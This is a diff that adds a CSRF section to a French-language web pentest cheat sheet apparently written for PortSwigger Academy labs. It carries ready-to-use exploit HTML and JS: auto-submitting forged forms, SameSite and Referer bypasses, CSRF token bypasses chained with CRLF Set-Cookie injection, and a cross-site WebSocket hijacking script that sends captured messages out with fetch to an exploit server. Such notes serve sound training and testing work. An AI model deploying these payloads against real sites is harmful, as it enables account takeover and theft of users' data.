@@ -101,6 +101,13 @@ Autres conventions :
   - [[#Multi-factor authentication - Bypass de l'étape]]
   - [[#Multi-factor authentication - Brute force du code]]
   - [[#Multi-factor authentication - Réponse manipulable]]
+- [[#CSRF]]
+  - [[#CSRF - Exploit HTML de base]]
+  - [[#CSRF - Bypass du jeton]]
+  - [[#CSRF - Bypass SameSite]]
+  - [[#CSRF - Bypass du Referer]]
+  - [[#CSRF - Injection de cookie]]
+  - [[#CSRF - Encodage d'URL]]
 - [[#Outils Burp transverses]]
   - [[#Outils Burp - Intruder]]
   - [[#Outils Burp - Turbo Intruder]]
@@ -1876,6 +1883,201 @@ La valeur d'origine de la réponse est `"verified":false` ; la valeur à essayer
 ```text
 # MFA-6 reponse de verification
 "verified":true
+```
+
+## CSRF
+
+Note détaillée : [[CSRF]] ; fiches : [[CSRF-bypass-jeton]], [[CSRF-bypass-samesite]], [[CSRF-bypass-referer]], [[CSRF-injection-cookie]]
+
+**Quand l'utiliser** : une action state-changing (`change-email`, `change-password`, transfer, add-user) qui s'appuie sur un cookie de session envoyé automatiquement, sans jeton correctement lié ou avec une validation Referer faible.
+**Détection** : en Burp Repeater, altérer puis supprimer le jeton, basculer POST en GET, supprimer puis forger le Referer. Un premier `302` sur une variante défensive désactivée signe la faille. Lire ensuite l'attribut `SameSite` du cookie session pour choisir le mode de livraison (`<img>`, form auto-submit, `document.location =`).
+
+Placeholders propres à cette section : `<LAB>` pour `<lab-id>.web-security-academy.net`, `<EXPLOIT>` pour `<exploit-id>.exploit-server.net`, `<SIBLING>` pour un sous-domaine partageant l'eTLD+1 avec `<LAB>`. `<T>` est un jeton CSRF capturé, `<K>` la valeur d'un cookie annexe type `csrfKey`.
+
+### CSRF - Exploit HTML de base
+
+| Réf. | Situation | Signal attendu | Remarque |
+|---|---|---|---|
+| CSRF-B1 | POST sans jeton, cookie session `SameSite=None` | e-mail modifié chez la victime | sous-ressource suffit si `SameSite=None`, sinon basculer sur top-level |
+| CSRF-B2 | Action acceptée en GET, cookie `SameSite=None` | `GET` cross-site visible dans les logs | ne part pas sur un cookie `Lax` ou `Strict` depuis `<img>` |
+| CSRF-B3 | Action acceptée en GET, cookie `SameSite=Lax` | navigation top-level, cookie envoyé | inutile avec `Strict` |
+
+```html
+<!-- CSRF-B1 exploit POST auto-submit -->
+<html><body>
+  <form action="https://<LAB>/my-account/change-email" method="POST">
+    <input type="hidden" name="email" value="pwned@attacker-exploit.net">
+  </form>
+  <script>document.forms[0].submit();</script>
+</body></html>
+```
+
+```html
+<!-- CSRF-B2 exploit GET via img -->
+<img src="https://<LAB>/my-account/change-email?email=pwned@attacker-exploit.net">
+```
+
+```html
+<!-- CSRF-B3 exploit GET top-level via document.location -->
+<script>
+  document.location = "https://<LAB>/my-account/change-email?email=pwned@attacker-exploit.net";
+</script>
+```
+
+### CSRF - Bypass du jeton
+
+Détail et chaînage avec primitive d'injection cookie : [[CSRF-bypass-jeton]].
+
+| Réf. | Situation | Signal attendu | Remarque |
+|---|---|---|---|
+| CSRF-J1 | Validation seulement en POST | `GET` sans jeton renvoie `302` | basculer sur `CSRF-B2` ou `CSRF-B3` |
+| CSRF-J2 | Validation seulement si présent | POST sans paramètre `csrf` renvoie `302` | retirer entièrement le champ `csrf` de `CSRF-B1` |
+| CSRF-J3 | Jeton non lié à la session | jeton d'un compte attaquant accepté avec le cookie victime | capturer le jeton attaquant frais, l'injecter dans le formulaire |
+| CSRF-J4 | Jeton lié à un cookie annexe (`csrfKey`) | la paire `csrfKey` + `csrf` attaquant passe avec le cookie session victime | exige une primitive d'injection cookie ([[CSRF-injection-cookie]]) |
+| CSRF-J5 | Double-submit (cookie `csrf` et paramètre `csrf` à la même valeur) | valeur arbitraire identique des deux côtés passe | exige une primitive d'injection cookie |
+
+```html
+<!-- CSRF-J3 jeton non-lie-session -->
+<html><body>
+  <form action="https://<LAB>/my-account/change-email" method="POST">
+    <input type="hidden" name="email" value="pwned@attacker-exploit.net">
+    <input type="hidden" name="csrf" value="<T>">
+  </form>
+  <script>document.forms[0].submit();</script>
+</body></html>
+```
+
+```html
+<!-- CSRF-J4 jeton lie a csrfKey, injection via CRLF -->
+<html><body>
+  <form action="https://<LAB>/my-account/change-email" method="POST">
+    <input type="hidden" name="email" value="pwned@attacker-exploit.net">
+    <input type="hidden" name="csrf" value="<T>">
+  </form>
+  <img src="https://<LAB>/?search=foo%0d%0aSet-Cookie:%20csrfKey=<K>%3b%20SameSite=None" onerror="document.forms[0].submit()">
+</body></html>
+```
+
+```html
+<!-- CSRF-J5 double-submit, injection via CRLF -->
+<html><body>
+  <form action="https://<LAB>/my-account/change-email" method="POST">
+    <input type="hidden" name="email" value="pwned@attacker-exploit.net">
+    <input type="hidden" name="csrf" value="fake">
+  </form>
+  <img src="https://<LAB>/?search=foo%0d%0aSet-Cookie:%20csrf=fake%3b%20SameSite=None" onerror="document.forms[0].submit()">
+</body></html>
+```
+
+### CSRF - Bypass SameSite
+
+Détail et variantes : [[CSRF-bypass-samesite]].
+
+| Réf. | Situation | Signal attendu | Remarque |
+|---|---|---|---|
+| CSRF-S1 | Cookie `SameSite=Lax`, framework qui lit `_method` | le serveur route sur le handler POST et ne vérifie pas le jeton | depuis une navigation top-level |
+| CSRF-S2 | Cookie `SameSite=Strict`, gadget de redirection côté client | la cible émet une requête same-site vers son propre endpoint sensible | exige un paramètre contrôlé réutilisé dans `window.location` |
+| CSRF-S3 | Cookie `SameSite=Strict`, XSS reflétée sur un sibling | la WebSocket ou le `fetch` depuis le sibling est same-site, cookie envoyé | combiner avec exfiltration vers `<EXPLOIT>/log` |
+
+```html
+<!-- CSRF-S1 lax via method override -->
+<script>
+  document.location = "https://<LAB>/my-account/change-email?_method=POST&email=pwned@attacker-exploit.net";
+</script>
+```
+
+```html
+<!-- CSRF-S2 strict via gadget client-side redirect -->
+<script>
+  document.location = "https://<LAB>/post/comment/confirmation?postId=1/../../my-account/change-email?email=pwned%40attacker-exploit.net%26submit=1";
+</script>
+```
+
+```js
+// CSRF-S3 strict via CSWSH, script injecte sur <SIBLING>
+var ws = new WebSocket("wss://<LAB>/chat");
+ws.onmessage = function(e) {
+    fetch("https://<EXPLOIT>/exfil?d=" + encodeURIComponent(e.data));
+};
+ws.onopen = function() { ws.send("READY"); };
+```
+
+### CSRF - Bypass du Referer
+
+Détail et variantes : [[CSRF-bypass-referer]].
+
+| Réf. | Situation | Signal attendu | Remarque |
+|---|---|---|---|
+| CSRF-R1 | Absence du Referer tolérée | action exécutée sans Referer | `<meta name="referrer" content="no-referrer">` |
+| CSRF-R2 | Validation par sous-chaîne, absence rejetée | Referer qui contient `<LAB>` en query | `unsafe-url` + `history.pushState` |
+| CSRF-R3 | Validation par préfixe | Referer qui commence par `https://<LAB>` | lab domain en sous-domaine d'un domaine attaquant, hors PortSwigger |
+
+```html
+<!-- CSRF-R1 absence du Referer -->
+<html>
+<head><meta name="referrer" content="no-referrer"></head>
+<body>
+  <form action="https://<LAB>/my-account/change-email" method="POST">
+    <input type="hidden" name="email" value="pwned@attacker-exploit.net">
+  </form>
+  <script>document.forms[0].submit();</script>
+</body>
+</html>
+```
+
+```html
+<!-- CSRF-R2 sous-chaine via unsafe-url + pushState -->
+<html>
+<head><meta name="referrer" content="unsafe-url"></head>
+<body>
+  <script>history.pushState("", "", "/?<LAB>");</script>
+  <form action="https://<LAB>/my-account/change-email" method="POST">
+    <input type="hidden" name="email" value="pwned@attacker-exploit.net">
+  </form>
+  <script>document.forms[0].submit();</script>
+</body>
+</html>
+```
+
+### CSRF - Injection de cookie
+
+Détail et portée : [[CSRF-injection-cookie]].
+
+| Réf. | Situation | Signal attendu | Remarque |
+|---|---|---|---|
+| CSRF-C1 | CRLF reflété dans un header de réponse | `Set-Cookie` injecté apparaît sur sa propre ligne | filtres CR/LF récents à vérifier |
+| CSRF-C2 | Pose + submit chaînés | formulaire envoyé après pose du cookie | `onerror` d'un `<img>` qui échoue à charger |
+| CSRF-C3 | Pose depuis une XSS sur sibling | cookie posé avec `Domain=.parent.com` | nécessite une XSS fiable sur le sibling |
+
+```http
+# CSRF-C1 detection CRLF
+GET /?search=foo%0d%0aSet-Cookie:%20canary=injected HTTP/1.1
+```
+
+```http
+# CSRF-C1 pose csrfKey (ou csrf pour double-submit)
+GET /?search=foo%0d%0aSet-Cookie:%20csrfKey=<K>%3b%20SameSite=None HTTP/1.1
+```
+
+```js
+// CSRF-C3 pose cookie depuis XSS sous-domaine
+document.cookie = "csrfKey=<K>; Domain=.example.com; Path=/; SameSite=None; Secure";
+```
+
+### CSRF - Encodage d'URL
+
+| Séquence | Caractère | Quand l'utiliser |
+|---|---|---|
+| `%26` | `&` | dans la valeur d'un paramètre pour éviter qu'un décodage fende la valeur en deux params (gadget client-side redirect) |
+| `%3b` | `;` | dans un `Set-Cookie` injecté par CRLF, pour attacher `SameSite=None` à la même directive |
+| `%3F` | `?` | dans un chemin, pour qu'une query reste dans la valeur après normalisation |
+| `%0d%0a` | CRLF | pour créer un nouvel en-tête dans une valeur reflétée |
+| `%40` | `@` | dans la valeur d'un e-mail cible imbriqué dans une URL |
+
+Encodage typique dans un query param imbriqué :
+```
+original : email=pwned@attacker.net&submit=1
+dans un postId : email=pwned%40attacker.net%26submit=1
 ```
 
 ## Outils Burp transverses
